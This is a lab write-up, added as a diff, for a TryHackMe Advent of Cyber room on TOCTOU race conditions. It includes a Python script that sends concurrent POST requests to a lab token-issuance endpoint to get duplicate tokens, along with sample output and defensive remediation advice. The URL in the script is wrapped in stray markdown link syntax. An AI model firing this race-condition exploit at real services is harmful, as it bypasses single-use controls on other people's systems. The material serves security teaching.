@@ -1,0 +1,100 @@
+# Advent of Cyber 2026 — Day 12: Last Cookie Standing
+
+* **Platform:** TryHackMe ([Last Cookie Standing](https://tryhackme.com/room/raceconditions-aoc2026-k7m4qz9x2p))
+* **Event:** Advent of Cyber 2026 (Day 12)
+* **Difficulty:** Easy
+* **Category:** Web Application Security / Race Conditions (TOCTOU)
+* **Environment:** Isolated TryHackMe Lab & AttackBox (`10.114.186.79`)
+
+---
+
+## 1. Overview & Scenario
+
+In **Last Cookie Standing**, McSkidy investigates an issue in a web portal where multiple investigation tokens can be generated for the same report. Rather than relying on a single sequential request, exploiting the endpoint requires sending concurrent requests in a tight time window so overlapping execution paths bypass single-token checks.
+
+### Lab Objectives
+* Identify how concurrent requests interact with shared application state.
+* Test token-issuance behavior using parallel execution in Python (`ThreadPoolExecutor`).
+* Observe duplicate investigation token creation in the lab portal and verify completion.
+* Document defensive controls to prevent race conditions in state-changing endpoints.
+
+---
+
+## 2. How Race Conditions Work (TOCTOU)
+
+A **Time-of-Check to Time-of-Use (TOCTOU)** race condition happens when an application checks a condition and later acts on it without synchronizing access to the underlying resource:
+
+1. **Check Phase (TOC):** Multiple concurrent requests arrive at nearly the same time and check whether a token has already been issued for a given report ID. Because no lock or atomic write has completed yet, each request sees no existing token.
+2. **Race Window:** While requests are in flight, database reads/writes or application-level state updates overlap.
+3. **Use Phase (TOU):** More than one request passes the check and proceeds to issue a token, resulting in duplicate tokens for the same target record.
+
+---
+
+## 3. Lab Setup & Execution Workflow
+
+### Step 1: Verify Target & Endpoint Details
+* Confirm the lab instance IP (for example, `10.114.186.79`) and inspect the token-issuance request in Task 2 / browser Developer Tools (`Network` tab) to verify the exact path, HTTP method (`POST`), and payload format.
+* Reset the target report state if a single token was already issued prior to running the concurrency test.
+
+### Step 2: Create and Run the Concurrency Script
+Save the exploit/test script via a terminal heredoc and execute it with `python3`:
+
+```bash
+cat << 'EOF' > race.py
+import concurrent.futures
+import requests
+
+URL = "[http://10.114.186.79/api/reports/12/issue-token](http://10.114.186.79/api/reports/12/issue-token)"
+
+def issue_token():
+    response = requests.post(URL)
+    try:
+        return response.status_code, response.json()
+    except ValueError:
+        return response.status_code, response.text
+
+if __name__ == "__main__":
+    with concurrent.futures.ThreadPoolExecutor(max_workers=10) as executor:
+        results = list(executor.map(lambda _: issue_token(), range(10)))
+
+    for status, body in results:
+        print(f"[{status}] {body}")
+EOF
+python3 race.py
+Step 3: Check Portal State
+Refresh the incident review portal in the browser to inspect the token history for the report and confirm multiple tokens were recorded.
+
+4. Terminal & Portal Previews
+Terminal Output Preview
+Plaintext
+root@ip-10-114-169-16:~# python3 race.py
+[200] {'status': 'issued', 'report_id': 12, 'token': '<redacted-token-1>'}
+[200] {'status': 'issued', 'report_id': 12, 'token': '<redacted-token-2>'}
+[409] {'error': 'Investigation token already issued for this report'}
+[409] {'error': 'Investigation token already issued for this report'}
+[409] {'error': 'Investigation token already issued for this report'}
+...
+Portal Verification Preview
+Plaintext
++-------------------------------------------------------+
+| Wareville Incident Review Portal — Report #12         |
++-------------------------------------------------------+
+| Status: Duplicate investigation tokens detected       |
+| Token History: Multiple tokens issued concurrently    |
+| Verification: Lab task completed (100%)               |
++-------------------------------------------------------+
+5. Defensive Remediation
+To harden token generation and similar state-transition endpoints against race conditions:
+
+Enforce Database Constraints: Add a UNIQUE constraint (or unique index) on the column/key that must remain unique per entity so the database rejects duplicate inserts atomically.
+
+Use Atomic Transactions & Locks: Perform the existence check and record creation inside a single database transaction using row-level locking (SELECT ... FOR UPDATE) or atomic upsert/conflict handling.
+
+Serialize or Deduplicate Requests: Apply mutex/distributed locks or idempotency keys per target identifier when handling concurrent state mutations.
+
+Monitor Anomalous Activity: Log and alert on repeated token-issuance attempts or rapid bursts of POST requests targeting the same report ID.
+
+6. Key Takeaways
+Sequential requests often miss timing bugs because the state is updated before the next request starts; concurrent workers are needed to expose narrow race windows.
+
+Relying solely on application-level "check then insert" logic is fragile under concurrency without database-level enforcement.
